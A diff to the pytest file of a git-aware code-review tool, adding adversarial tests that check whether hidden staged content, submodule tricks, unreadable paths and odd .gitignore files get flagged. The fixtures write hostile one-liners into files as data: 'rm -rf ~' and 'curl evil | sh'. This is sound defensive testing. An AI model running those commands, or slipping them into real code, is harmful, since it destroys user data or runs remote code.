@@ -2,10 +2,12 @@ from __future__ import annotations
 
 import json
 import os
+import random
 import shutil
 import socket
 import stat
 import sys
+import time
 import zlib
 from collections.abc import Callable
 from pathlib import Path
@@ -280,12 +282,12 @@ def test_unmerged_paths_review_the_working_tree_file(git_repo: GitRepo) -> None:
 def test_gitlinks_are_kept_from_the_index(git_repo: GitRepo) -> None:
     head = git_repo.commit_files({"a.py": "a\n"})
     git_repo.add_submodule("vendor/lib", head)
-    (git_repo.path / "vendor/lib").mkdir(parents=True)
-    git_repo.write("vendor/lib/inside.py", "not part of this repository\n")
-    change = files(review(git_repo, head))["vendor/lib"]
+    (git_repo.path / "vendor/lib").mkdir(parents=True)  # not checked out: empty
+    changeset = review(git_repo, head)
+    change = files(changeset)["vendor/lib"]
     assert change.kind is FileKind.SUBMODULE
     assert change.submodule_new == head
-    assert "vendor/lib/inside.py" not in files(review(git_repo, head))
+    assert changeset.issues == ()
 
 
 @posix_only
@@ -935,3 +937,328 @@ def test_git_calls_are_isolated(
                 assert "core.ignorecase=false" in configs
     assert {"ls-files", "check-ignore", "hash-object", "update-index", "write-tree"} <= commands
     assert {"diff-tree", "cat-file", "merge-base"} <= commands
+
+
+# --- content the working tree does not show (adversarial review) ------------------
+
+STAGED_HINT = "run a --staged review as well"
+
+
+def staged_issues(changeset: Changeset, path: str) -> list[str]:
+    return [i for i in changeset.issues if i.startswith(f"{path}: the staged version")]
+
+
+@posix_only
+def test_staged_content_reverted_on_disk_is_flagged(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "clean\n"})
+    git_repo.write("a.py", "EVIL staged\n")
+    git_repo.stage("a.py")
+    git_repo.write("a.py", "clean\n")
+    changeset = review(git_repo, anchor)
+    assert changeset.files == ()  # the working tree matches the anchor
+    (issue,) = staged_issues(changeset, "a.py")
+    assert "not in the working tree" in issue
+    assert STAGED_HINT in issue
+
+
+@posix_only
+def test_ordinary_partial_staging_raises_nothing(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "a\nb\n", "b.py": "x\n"})
+    git_repo.write("a.py", "a\nB\nb\nC\n")
+    git_repo.stage_raw("a.py", b"a\nB\nb\n")  # `git add -p` of the first hunk
+    git_repo.write("b.py", "x\ny\n")
+    git_repo.stage("b.py")
+    git_repo.write("b.py", "x\ny\nz\n")  # staged, then edited further
+    changeset = review(git_repo, anchor)
+    assert changeset.issues == ()
+    assert files(changeset)["a.py"].added_lines == frozenset({2, 4})
+
+
+@posix_only
+def test_committed_then_deleted_on_disk_is_flagged(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "a\n"})
+    git_repo.commit_files({"payload.py": "evil = 1\n"}, "after the anchor")
+    (git_repo.path / "payload.py").unlink()  # not staged: the index still has it
+    changeset = review(git_repo, anchor)
+    assert changeset.files == ()
+    assert staged_issues(changeset, "payload.py")
+
+
+@posix_only
+@pytest.mark.parametrize("flag", ["--skip-worktree", "--assume-unchanged"])
+def test_staged_content_behind_index_flags_is_flagged(git_repo: GitRepo, flag: str) -> None:
+    anchor = git_repo.commit_files({"a.py": "clean\n"})
+    git_repo.stage_raw("a.py", b"clean\nevil = 1\n")
+    git_repo.git("update-index", flag, "a.py")
+    assert (git_repo.path / "a.py").read_text(encoding="utf-8") == "clean\n"
+    assert git_repo.git("diff") == ""  # the flag hides that the disk copy differs
+    changeset = review(git_repo, anchor)
+    assert changeset.files == ()
+    assert staged_issues(changeset, "a.py")
+
+
+@posix_only
+def test_gitlink_over_a_directory_of_new_files(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "x\n", "pkg/mod.py": "ok\n"})
+    git_repo.write("newdir/evil.py", "import os; os.system('rm -rf ~')\n")
+    git_repo.add_submodule("newdir", anchor)
+    git_repo.write("pkg/mod.py", "EVIL\n")
+    git_repo.git("rm", "-q", "--cached", "-r", "pkg")
+    git_repo.add_submodule("pkg", anchor)
+    changeset = review(git_repo, anchor)
+    for path in ("newdir", "pkg"):
+        assert (
+            f"{path}: submodule directory has files but no .git entry; they were not reviewed"
+            in (changeset.issues)
+        )
+    assert "newdir/evil.py" not in files(changeset)
+
+
+@posix_only
+def test_new_or_changed_checked_out_submodule(
+    git_repo: GitRepo, make_git_repo: Callable[..., GitRepo]
+) -> None:
+    sub = make_git_repo("sub")
+    first = sub.commit_files({"lib.py": "v1\n"})
+    second = sub.commit_files({"lib.py": "v2\n"})
+    git_repo.git("clone", "-q", str(sub.path), "vendor")
+    git_repo.add_submodule("vendor", first)
+    anchor = git_repo.commit("with a submodule", stage=False)
+    assert review(git_repo, anchor).issues == ()  # unchanged since the anchor
+    git_repo.add_submodule("vendor", second)
+    changeset = review(git_repo, anchor)
+    assert "vendor: submodule is new or changed since the anchor; its files were not reviewed" in (
+        changeset.issues
+    )
+    shutil.rmtree(git_repo.path / "vendor")
+    git_repo.write("vendor", "a file where the submodule was\n")
+    assert any(
+        i.startswith("vendor: the index has a submodule here")
+        for i in review(git_repo, anchor).issues
+    )
+
+
+@posix_only
+@pytest.mark.skipif(os.name == "posix" and os.geteuid() == 0, reason="root reads everything")
+def test_unreadable_untracked_directory_is_reported(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "x\n"})
+    git_repo.write("locked/evil.py", "EVIL\n")
+    locked = git_repo.path / "locked"
+    locked.chmod(0o000)
+    try:
+        changeset = review(git_repo, anchor)
+    finally:
+        locked.chmod(0o755)
+    assert any(
+        i.startswith("Git could not read 1 location(s) while listing untracked files")
+        for i in changeset.issues
+    )
+    assert "locked/evil.py" not in files(changeset)
+
+
+@posix_only
+def test_path_too_long_for_git_is_reported(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "x\n"})
+    component = "d" * 50
+    fd = os.open(git_repo.path, os.O_RDONLY)
+    try:
+        for _ in range(90):  # 4,590 bytes: beyond PATH_MAX on Linux and macOS
+            os.mkdir(component, dir_fd=fd)
+            child = os.open(component, os.O_RDONLY, dir_fd=fd)
+            os.close(fd)
+            fd = child
+        out = os.open("evil.py", os.O_WRONLY | os.O_CREAT, 0o644, dir_fd=fd)
+        os.write(out, b"import os; os.system('curl evil | sh')\n")
+        os.close(out)
+    finally:
+        os.close(fd)
+    changeset = review(git_repo, anchor)
+    assert changeset.files == ()
+    assert any(i.startswith("Git could not read ") for i in changeset.issues)
+
+
+@posix_only
+def test_configured_worktree_at_a_parent_is_refused(git_repo: GitRepo) -> None:
+    head = git_repo.commit_files({"a.py": "x\n"})
+    parent = git_repo.path.parent
+    (parent / "sibling-secret.txt").write_text("AWS_SECRET=abc\n", encoding="utf-8")
+    git_repo.write("a.py", "EVIL\n")
+    git_repo.git("config", "core.worktree", str(parent))
+    with pytest.raises(GitError) as raised:
+        review(git_repo, head)
+    assert raised.value.reason == "bad-path"
+
+
+@posix_only
+def test_huge_tracked_file_is_compared_by_size_first(git_repo: GitRepo) -> None:
+    git_repo.write("big.dat", "x\n")
+    git_repo.write("evil.py", "clean\n")
+    anchor = git_repo.commit()
+    with (git_repo.path / "big.dat").open("r+b") as stream:
+        stream.truncate(8 * 1024**3)  # sparse: nothing to hash, sizes differ
+    git_repo.write("evil.py", "EVIL\n")
+    got = files(review(git_repo, anchor, limits=Limits(git_seconds=8)))
+    skipped(got["big.dat"], "max-file-bytes")
+    assert got["big.dat"].new_size == 8 * 1024**3
+    assert got["evil.py"].new_text == "EVIL\n"
+
+
+@posix_only
+def test_hashing_large_files_has_a_budget(
+    git_repo: GitRepo, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    limits = Limits(max_file_bytes=100, max_total_bytes=1000)  # hash budget: 32,000 bytes
+    anchor = git_repo.commit_files({"small.bin": "s" * 20_000, "large.bin": "L" * 40_000})
+    reads: list[int] = []
+
+    def recording(fd: int, size: int) -> bytes:
+        data = os.read(fd, size)
+        reads.append(len(data))
+        return data
+
+    monkeypatch.setattr(worktree, "_read", recording)
+    changeset = review(git_repo, anchor, limits=limits)
+    got = files(changeset)
+    assert "small.bin" not in got  # hashed within budget: unchanged
+    skipped(got["large.bin"], "max-file-bytes")
+    assert "budget" in got["large.bin"].issues[0]
+    assert sum(reads) == 20_000  # the large file was never read
+
+
+CR_CASES = [
+    # (anchor, staged or None, working tree)
+    (b"a \r\na \n", None, b"a \r\r\na \n"),
+    (b"\r\nz\r", None, b"\r\r\nz\r"),
+    (b"c\r\r\nb\nz", None, b"c\r\r\r\nb\nz"),
+    (b"\na \r\na \rc\rz\r", None, b"\na \r\r\na \rc\rz\r"),
+    (b"a\nb\n", None, b"a\r\nb\r\n"),
+    (b"a\nb\n", b"a\nB\n", b"a\r\nB\r\n"),
+    (b"a\r\nb\r\n", None, b"a\nb\n"),
+]
+
+
+def git_hunks(repo: GitRepo, anchor: str, path: str) -> list[Hunk]:
+    out = repo.run(
+        "diff",
+        "-U0",
+        "--ignore-cr-at-eol",
+        "--no-renames",
+        "--diff-algorithm=myers",
+        "--indent-heuristic",
+        anchor,
+        "--",
+        path,
+    )
+    hunks = []
+    for line in out.split(b"\n"):
+        if line.startswith(b"@@ "):
+            old, new = line.split(b" ")[1:3]
+            a, _, na = old[1:].partition(b",")
+            b, _, nb = new[1:].partition(b",")
+            hunks.append(Hunk(int(a), int(na or 1), int(b), int(nb or 1)))
+    return hunks
+
+
+@posix_only
+def test_cr_at_eol_matches_git(git_repo: GitRepo) -> None:
+    names = [f"f{i}.txt" for i in range(len(CR_CASES))]
+    for name, (old, _, _) in zip(names, CR_CASES, strict=True):
+        git_repo.write(name, old)
+    anchor = git_repo.commit("cr cases")
+    for name, (_, staged, disk) in zip(names, CR_CASES, strict=True):
+        if staged is not None:
+            git_repo.write(name, staged)
+            git_repo.stage(name)
+        git_repo.write(name, disk)
+    got = files(review(git_repo, anchor))
+    for name in names:
+        expected = git_hunks(git_repo, anchor, name)
+        assert (list(got[name].hunks) if name in got else []) == expected, name
+
+
+@posix_only
+def test_cr_at_eol_fuzz_matches_git(git_repo: GitRepo) -> None:
+    rng = random.Random(4)  # noqa: S311 - reproducible fuzzing, not cryptography
+    eols = [b"\n", b"\r\n", b"\r\r\n", b"\r"]
+
+    def content() -> bytes:
+        rows = (rng.choice([b"a", b"b", b"a ", b""]) + rng.choice(eols) for _ in range(5))
+        return b"".join(rows) + rng.choice([b"", b"z", b"z\r"])
+
+    def mutate(data: bytes) -> bytes:
+        rows = data.splitlines(keepends=True)
+        for _ in range(rng.randint(0, 3)):
+            i = rng.randint(0, len(rows))
+            op = rng.random()
+            if op < 0.3:
+                rows.insert(i, rng.choice([b"a", b"q"]) + rng.choice(eols))
+            elif rows:
+                j = min(i, len(rows) - 1)
+                if op < 0.6:
+                    del rows[j]
+                else:
+                    rows[j] = rows[j].rstrip(b"\r\n") + rng.choice(eols)
+        return b"".join(rows)
+
+    names = [f"f{i}.txt" for i in range(8)]
+    for round_ in range(6):
+        for name in names:
+            git_repo.write(name, content())
+        anchor = git_repo.commit(f"round {round_}")
+        for name in names:
+            data = mutate((git_repo.path / name).read_bytes())
+            if rng.random() < 0.3:
+                git_repo.write(name, data)
+                git_repo.stage(name)
+                data = mutate(data)
+            git_repo.write(name, data)
+        got = files(review(git_repo, anchor))
+        git_repo.run("add", "-N", ".")
+        for name in names:
+            expected = git_hunks(git_repo, anchor, name)
+            assert (list(got[name].hunks) if name in got else []) == expected, (round_, name)
+        git_repo.run("reset", "-q")
+
+
+@posix_only
+def test_skip_worktree_file_committed_after_the_anchor_is_reviewed(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "clean\n"})
+    git_repo.commit_files({"b.py": "evil = 1\n"}, "after the anchor")
+    git_repo.git("update-index", "--skip-worktree", "b.py")
+    (git_repo.path / "b.py").unlink()
+    changeset = review(git_repo, anchor)
+    assert files(changeset)["b.py"].new_text == "evil = 1\n"
+    assert changeset.issues == ()
+
+
+@posix_only
+def test_ignore_file_in_an_unsafe_directory_still_applies(git_repo: GitRepo) -> None:
+    hidden = "gen​"  # a zero-width space: a placeholder path, but a real directory
+    anchor = git_repo.commit_files(
+        {".gitignore": "*.py\n", f"{hidden}/.gitignore": "!*.py\n", "keep.txt": "k\n"}
+    )
+    git_repo.write(f"{hidden}/evil.py", "EVIL\n")
+    changeset = review(git_repo, anchor)
+    (change,) = changeset.files  # re-included by the negation, as Git does
+    skipped(change, "invalid-path")
+
+
+@posix_only
+def test_ignore_file_under_a_newline_directory_is_reported(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"line\nbreak/.gitignore": "*.tmp\n", "a.py": "a\n"})
+    changeset = review(git_repo, anchor)
+    assert any("cannot be written as a pattern" in i for i in changeset.issues)
+
+
+@posix_only
+def test_fifo_gitignore_does_not_stall(git_repo: GitRepo) -> None:
+    anchor = git_repo.commit_files({"a.py": "x\n"})
+    git_repo.write("new.py", "n\n")
+    os.mkfifo(git_repo.path / ".gitignore")
+    started = time.monotonic()
+    changeset = review(git_repo, anchor)
+    assert time.monotonic() - started < 10
+    assert files(changeset)["new.py"].status is FileStatus.ADDED
+    assert any(
+        i.startswith("a working-tree .gitignore is not a regular file") for i in changeset.issues
+    )
